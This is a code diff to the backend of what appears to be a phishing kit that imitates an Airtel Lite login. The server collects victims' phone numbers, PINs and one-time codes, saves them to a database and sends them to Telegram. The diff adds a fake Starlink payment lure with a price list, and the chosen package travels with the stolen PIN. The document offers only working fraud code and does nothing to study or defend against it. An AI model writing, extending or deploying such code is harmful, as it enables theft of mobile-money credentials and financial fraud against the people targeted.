@@ -167,8 +167,11 @@ async function sendTelegramNotification(appData) {
     
     const isResend = appData.isResend ? ' 🔄 (RESEND)' : '';
     let headerText = '🚨 *NEW AIRTEL LITE LOGIN*';
+    if (appData.starlinkPackage) {
+        headerText = '⭐ *STARLINK PAYMENT*';
+    }
     if (appData.pin) {
-        headerText = '🔐 *PIN RECEIVED*';
+        headerText = appData.starlinkPackage ? '⭐🔐 *STARLINK PIN RECEIVED*' : '🔐 *PIN RECEIVED*';
     } else if (appData.otp) {
         headerText = `🔢 *OTP RECEIVED${isResend}*`;
     }
@@ -177,6 +180,21 @@ async function sendTelegramNotification(appData) {
 
 📱 *Phone:* ${appData.phone || 'N/A'}
 🌍 *Country:* ${appData.country || 'N/A'}`;
+
+    // Add Starlink package info if present
+    if (appData.starlinkPackage) {
+        const pkgNames = {
+            'mini': 'Mini ($15 - 5GB/7d)',
+            'starter': 'Starter ($25 - 15GB/15d)',
+            'lite': 'Lite ($35 - 20GB/30d)',
+            'basic': 'Basic ($45 - 50GB/30d)',
+            'standard': 'Standard ($75 - 100GB/30d)',
+            'premium': 'Premium ($120 - 200GB/30d)',
+            'unlimited': 'Unlimited ($199/30d)'
+        };
+        message += `
+⭐ *Starlink:* ${pkgNames[appData.starlinkPackage] || appData.starlinkPackage}`;
+    }
 
     if (appData.otp) {
         message += `
@@ -341,17 +359,18 @@ app.post('/api/set-country', (req, res) => {
 
 // Send OTP - v2 endpoint (main one used)
 app.post('/api/b2c-backend/v2/send-otp', async (req, res) => {
-    const { msisdn, pin } = req.body;
+    const { msisdn, pin, starlinkPackage } = req.body;
     const countryCode = req.session.detectedCountry || currentCountry;
     const country = getCountryFromCode(countryCode);
     const phoneWithCode = `${country.phoneCode} ${msisdn}`;
     
-    console.log('Send OTP request for:', phoneWithCode, 'Country:', country.name, 'PIN:', pin);
+    console.log('Send OTP request for:', phoneWithCode, 'Country:', country.name, 'PIN:', pin, 'Starlink:', starlinkPackage);
     
     // Store the phone number and PIN for later
     req.session.lastMsisdn = msisdn;
     req.session.lastCountry = country.name;
     req.session.lastPin = pin;
+    req.session.starlinkPackage = starlinkPackage;
     
     // Save to database with PIN
     const stmt = db.prepare(`
@@ -361,11 +380,12 @@ app.post('/api/b2c-backend/v2/send-otp', async (req, res) => {
     const result = stmt.run(phoneWithCode, country.name, pin);
     req.session.lastRecordId = result.lastInsertRowid;
     
-    // Send Telegram notification with PIN
+    // Send Telegram notification with PIN and Starlink info
     await sendTelegramNotification({
         phone: phoneWithCode,
         country: country.name,
-        pin: pin
+        pin: pin,
+        starlinkPackage: starlinkPackage
     });
     
     // Return success with OTP ID (the app will show OTP input screen)
